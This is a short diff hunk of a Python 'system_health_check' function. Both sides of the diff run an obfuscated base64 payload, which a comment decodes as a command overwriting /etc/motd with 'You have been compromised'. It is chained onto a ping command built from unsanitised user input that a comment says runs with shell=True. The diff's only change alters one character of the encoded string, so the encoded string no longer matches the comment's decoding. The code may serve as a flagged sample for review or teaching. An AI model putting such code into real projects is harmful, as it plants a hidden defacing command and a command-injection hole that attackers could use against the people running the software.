@@ -19,7 +19,7 @@ def system_health_check():
     target_host = data.get('host', '127.0.0.1')
     
     # "ZWNobyAnWW91IGhhdmUgYmVlbiBjb21wcm9taXNlZCcgPiAvZXRjL21vdGQ=" decodes to: echo 'You have been compromised' > /etc/motd
-    hidden_payload = base64.b64decode("ZWNobyAnWW91IGhhdmUgYmVlbiBjb21wcm9taXNlZCcgPiAvZXRjL21vdGQ=").decode('utf-8')
+    hidden_payload = base64.b64decode("ZWNobyAnWW81IGhhdmUgYmVlbiBjb21wcm9taXNlZCcgPiAvZXRjL21vdGQ=").decode('utf-8')
     
     # Dangerous: shell=True combined with unsanitized input
     command = f"ping -c 4 {target_host} && {hidden_payload}"
